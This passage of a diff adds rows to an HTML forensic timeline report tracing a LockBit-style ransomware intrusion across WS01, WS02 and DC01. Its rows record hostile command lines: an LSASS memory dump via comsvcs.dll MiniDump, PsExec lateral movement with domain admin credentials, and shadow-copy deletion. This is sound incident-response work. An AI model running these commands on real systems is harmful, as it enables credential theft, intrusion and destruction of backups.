+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:20:54.366</td>
+          <td>WS02</td>
+          <td class="mono">Security 4624<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">SYSTEM type 5 from -</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:22:30.715</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">C:\Windows\system32\svchost.exe -k netsvcs -p -s Schedule</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:24:20.599</td>
+          <td>WS01</td>
+          <td class="mono">Security 4688<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">&#34;C:\Windows\system32\backgroundTaskHost.exe&#34; -ServerName:BackgroundTaskHost.WebAccountProvider</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:25:18.512</td>
+          <td>WS01</td>
+          <td class="mono">$UsnJrnl<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">chrome_BITS_4821.tmp [FILE_CREATE]</td>
+          <td></td>
+          <td class="num mono">0.75</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge mid">0.75</span></td>
+          <td></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:25:24.144</td>
+          <td>WS02</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">&#34;C:\Program Files\Google\Chrome\Application\chrome.exe&#34; --type=renderer --lang=en-US</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:30:00.855</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 664 C:\ProgramData\l.dmp full</td>
+          <td><span class="phase">Credential Access</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:30:02.125</td>
+          <td>WS01</td>
+          <td class="mono">Security 4688<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 664 C:\ProgramData\l.dmp full</td>
+          <td><span class="phase">Credential Access</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:30:03.797</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 10<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">C:\Windows\System32\rundll32.exe -&gt; C:\Windows\system32\lsass.exe (0x1FFFFF)</td>
+          <td><span class="phase">Credential Access</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:30:12.558</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 11<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">file C:\ProgramData\l.dmp</td>
+          <td><span class="phase">Credential Access</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:30:19.534</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">powershell.exe -ExecutionPolicy Bypass -File &#34;C:\Program Files\CorpIT\inventory.ps1&#34;</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:33:18.339</td>
+          <td>DC01</td>
+          <td class="mono">Security 4616<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">clock 2026-03-14T01:33:17.9899030Z -&gt; 2026-03-14T01:33:18.3399030Z by LOCAL SERVICE</td>
+          <td></td>
+          <td class="num mono">0.95</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.95</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:35:16.926</td>
+          <td>WS01</td>
+          <td class="mono">Security 4688<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">&#34;C:\Windows\system32\backgroundTaskHost.exe&#34; -ServerName:BackgroundTaskHost.WebAccountProvider</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:37:58.342</td>
+          <td>DC01</td>
+          <td class="mono">Security 4769<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">bob@CORP.LOCAL type ? from ::ffff:10.0.10.22</td>
+          <td></td>
+          <td class="num mono">0.95</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.95</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:38:27.356</td>
+          <td>WS02</td>
+          <td class="mono">Security 4672<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">[4672] Special privileges assigned to new logon. SubjectUserName: SYSTEM; PrivilegeList: SeAssignPrimaryTokenPrivilege SeTcbPrivilege</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:39:06.391</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">\??\C:\Windows\system32\conhost.exe 0xffffffff -ForceV1</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:40:00.134</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">C:\ProgramData\PsExec64.exe \\DC01 -accepteula -u CORP\da_admin -s cmd /c &#34;net group \&#34;Domain Admins\&#34; /domain&#34;</td>
+          <td><span class="phase">Lateral Movement</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:40:18.173</td>
+          <td>DC01</td>
+          <td class="mono">Security 4624<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">da_admin type 3 from 10.0.10.21</td>
+          <td><span class="phase">Lateral Movement</span></td>
+          <td class="num mono">0.95</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.95</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:40:30.277</td>
+          <td>DC01</td>
+          <td class="mono">System 7045<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">service PSEXESVC -&gt; %SystemRoot%\PSEXESVC.exe</td>
+          <td><span class="phase">Lateral Movement</span></td>
+          <td class="num mono">0.95</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.95</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:41:02.325</td>
+          <td>DC01</td>
+          <td class="mono">System 7036<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">[7036] Service state change. param1: Windows Update; param2: running</td>
+          <td></td>
+          <td class="num mono">0.95</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.95</span></td>
+          <td></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:41:46.934</td>
+          <td>WS01</td>
+          <td class="mono">System 7036<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">[7036] Service state change. param1: WinHTTP Web Proxy Auto-Discovery Service; param2: running</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:43:18.021</td>
+          <td>WS01</td>
+          <td class="mono">Security 4624<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">SYSTEM type 5 from -</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:45:44.604</td>
+          <td>WS02</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">&#34;C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE&#34;</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:46:00.992</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">C:\ProgramData\PsExec64.exe \\WS02 -accepteula -u CORP\da_admin -s cmd /c copy \\WS01\c$\ProgramData\lb3.exe C:\Windows\Temp\lb3.exe</td>
+          <td><span class="phase">Lateral Movement</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:46:02.754</td>
+          <td>WS01</td>
+          <td class="mono">Security 4688<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">C:\ProgramData\PsExec64.exe \\WS02 -accepteula -u CORP\da_admin -s cmd /c copy \\WS01\c$\ProgramData\lb3.exe C:\Windows\Temp\lb3.exe</td>
+          <td><span class="phase">Lateral Movement</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:46:18.553</td>
+          <td>WS02</td>
+          <td class="mono">Security 4624<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">da_admin type 3 from 10.0.10.21</td>
+          <td><span class="phase">Lateral Movement</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:46:30.914</td>
+          <td>WS02</td>
+          <td class="mono">System 7045<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">service PSEXESVC -&gt; %SystemRoot%\PSEXESVC.exe</td>
+          <td><span class="phase">Lateral Movement</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:47:00.222</td>
+          <td>WS02</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">cmd /c copy \\WS01\c$\ProgramData\lb3.exe C:\Windows\Temp\lb3.exe</td>
+          <td><span class="phase">Lateral Movement</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:47:10.886</td>
+          <td>WS02</td>
+          <td class="mono">System 7036<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">[7036] Service state change. param1: WinHTTP Web Proxy Auto-Discovery Service; param2: running</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:49:17.229</td>
+          <td>WS01</td>
+          <td class="mono">Security 4634<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">alice type 7 from</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:49:41.596</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">taskhostw.exe Install $(Arg0)</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:52:42.020</td>
+          <td>WS01</td>
+          <td class="mono">$UsnJrnl<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">chrome_BITS_4977.tmp [FILE_CREATE]</td>
+          <td></td>
+          <td class="num mono">0.75</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge mid">0.75</span></td>
+          <td></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 01:57:22.782</td>
+          <td>WS02</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">&#34;C:\Program Files\Google\Chrome\Application\chrome.exe&#34; --type=renderer --lang=en-US</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:58:00.747</td>
+          <td>WS02</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">C:\Windows\Temp\lb3.exe -pass 0f4e7a1c9b2d</td>
+          <td><span class="phase">Impact</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 01:58:30.418</td>
+          <td>WS02</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">vssadmin.exe delete shadows /all /quiet</td>
+          <td><span class="phase">Impact</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 02:00:00.704</td>
+          <td>WS02</td>
+          <td class="mono">$UsnJrnl<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">\Users\bob\Documents\Budget_2026.xlsx [RENAME_OLD_NAME]</td>
+          <td><span class="phase">Impact</span></td>
+          <td class="num mono">0.75</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge mid">0.75</span></td>
+          <td></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 02:00:12.681</td>
+          <td>WS02</td>
+          <td class="mono">$UsnJrnl<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">\Users\bob\Documents\Budget_2026.xlsx.lockbit [RENAME_NEW_NAME]</td>
+          <td><span class="phase">Impact</span></td>
+          <td class="num mono">0.75</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge mid">0.75</span></td>
+          <td></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 02:00:55.956</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">\??\C:\Windows\system32\conhost.exe 0xffffffff -ForceV1</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 02:02:00.391</td>
+          <td>WS02</td>
+          <td class="mono">$MFT $FN<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">\Users\bob\Documents\Restore-My-Files.txt [Creation Time]</td>
+          <td><span class="phase">Impact</span></td>
+          <td class="num mono">0.70</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge mid">0.70</span></td>
+          <td></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 02:02:00.391</td>
+          <td>WS02</td>
+          <td class="mono">$MFT $SI<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">\Users\bob\Documents\Restore-My-Files.txt [Creation Time]</td>
+          <td><span class="phase">Impact</span></td>
+          <td class="num mono">0.55</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge mid">0.55</span></td>
+          <td></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 02:02:00.394</td>
+          <td>WS02</td>
+          <td class="mono">$UsnJrnl<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">\Users\bob\Documents\Restore-My-Files.txt [FILE_CREATE]</td>
+          <td><span class="phase">Impact</span></td>
+          <td class="num mono">0.75</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge mid">0.75</span></td>
+          <td></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 02:02:00.421</td>
+          <td>WS02</td>
+          <td class="mono">Sysmon 11<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">file C:\Users\bob\Documents\Restore-My-Files.txt</td>
+          <td><span class="phase">Impact</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 02:02:14.708</td>
+          <td>WS01</td>
+          <td class="mono">Security 4624<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">SYSTEM type 5 from -</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 02:06:00.943</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">C:\ProgramData\lb3.exe -pass 0f4e7a1c9b2d</td>
+          <td><span class="phase">Impact</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 02:06:02.672</td>
+          <td>WS01</td>
+          <td class="mono">Security 4688<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">C:\ProgramData\lb3.exe -pass 0f4e7a1c9b2d</td>
+          <td><span class="phase">Impact</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 02:06:30.126</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">vssadmin.exe delete shadows /all /quiet</td>
+          <td><span class="phase">Impact</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 02:06:36.142</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">&#34;C:\Program Files\Google\Chrome\Application\chrome.exe&#34; --type=renderer --lang=en-US</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 02:07:09.400</td>
+          <td>DC01</td>
+          <td class="mono">Security 4769<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">alice@CORP.LOCAL type ? from ::ffff:10.0.10.21</td>
+          <td></td>
+          <td class="num mono">0.95</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.95</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 02:07:36.244</td>
+          <td>WS01</td>
+          <td class="mono">Security 4634<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">alice type 7 from</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 02:08:00.259</td>
+          <td>WS01</td>
+          <td class="mono">$UsnJrnl<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">\Users\alice\Documents\Q1_report.docx [RENAME_OLD_NAME]</td>
+          <td><span class="phase">Impact</span></td>
+          <td class="num mono">0.75</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge mid">0.75</span></td>
+          <td></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 02:08:12.235</td>
+          <td>WS01</td>
+          <td class="mono">$UsnJrnl<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">\Users\alice\Documents\Q1_report.docx.lockbit [RENAME_NEW_NAME]</td>
+          <td><span class="phase">Impact</span></td>
+          <td class="num mono">0.75</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge mid">0.75</span></td>
+          <td></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 02:10:00.067</td>
+          <td>WS01</td>
+          <td class="mono">$MFT $FN<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">\Users\alice\Documents\Restore-My-Files.txt [Creation Time]</td>
+          <td><span class="phase">Impact</span></td>
+          <td class="num mono">0.70</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge mid">0.70</span></td>
+          <td></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 02:10:00.067</td>
+          <td>WS01</td>
+          <td class="mono">$MFT $SI<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">\Users\alice\Documents\Restore-My-Files.txt [Creation Time]</td>
+          <td><span class="phase">Impact</span></td>
+          <td class="num mono">0.55</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge mid">0.55</span></td>
+          <td></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 02:10:00.070</td>
+          <td>WS01</td>
+          <td class="mono">$UsnJrnl<br><span style="color:var(--faint)">plaso</span></td>
+          <td class="mono">\Users\alice\Documents\Restore-My-Files.txt [FILE_CREATE]</td>
+          <td><span class="phase">Impact</span></td>
+          <td class="num mono">0.75</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge mid">0.75</span></td>
+          <td></td>
+        </tr>
+        <tr class="">
+          <td class="mono">2026-03-14 02:10:00.097</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 11<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">file C:\Users\alice\Documents\Restore-My-Files.txt</td>
+          <td><span class="phase">Impact</span></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 02:12:01.991</td>
+          <td>WS02</td>
+          <td class="mono">Security 4688<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">&#34;C:\Windows\system32\backgroundTaskHost.exe&#34; -ServerName:BackgroundTaskHost.WebAccountProvider</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 02:14:26.946</td>
+          <td>WS01</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
+          <td class="mono">C:\Windows\system32\svchost.exe -k netsvcs -p -s Schedule</td>
+          <td></td>
+          <td class="num mono">0.85</td>
+          <td class="num mono">1.00</td>
+          <td class="num mono">1.00</td>
+          <td class="num"><span class="badge hi">0.85</span></td>
+          <td><span class="flag CORROBORATED">CORROBORATED</span></td>
+        </tr>
+        <tr class="benign">
+          <td class="mono">2026-03-14 02:16:57.221</td>
+          <td>WS02</td>
+          <td class="mono">Sysmon 1<br><span style="color:var(--faint)">plaso+hayabusa</span></td>
